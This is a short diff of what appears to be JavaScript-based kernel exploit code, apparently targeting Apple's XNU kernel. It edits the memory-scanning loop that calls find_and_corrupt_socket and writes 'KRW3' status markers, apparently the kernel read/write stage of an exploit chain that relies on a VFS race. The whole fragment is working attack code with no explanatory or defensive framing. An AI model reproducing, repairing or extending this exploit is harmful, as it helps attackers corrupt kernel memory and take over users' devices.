@@ -1436,12 +1436,9 @@
             let fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
             uwrite64(_marker_surface + 0x3F08n, 0x4b52573300000000n); // "KRW3"
             uwrite64(_marker_surface + 0x3F68n, fac_result);
-            // If found (fac_result=0n): advance to exit loop
-            // If not found (fac_result=-1n): advance by PAGE_SIZE
-            seeking_offset += (fac_result + 1n) * (search_mapping_size - seeking_offset) + (-fac_result) * PAGE_SIZE;
-          } else {
-            seeking_offset += PAGE_SIZE;
+            seeking_offset += (fac_result + 1n) * search_mapping_size + (-fac_result) * PAGE_SIZE;
           }
+          seeking_offset += PAGE_SIZE;
         }
         // Skip mach_vm_deallocate (hangs) — let kernel cleanup on exit
         // Skip mach_port_deallocate too — can hang after VFS race
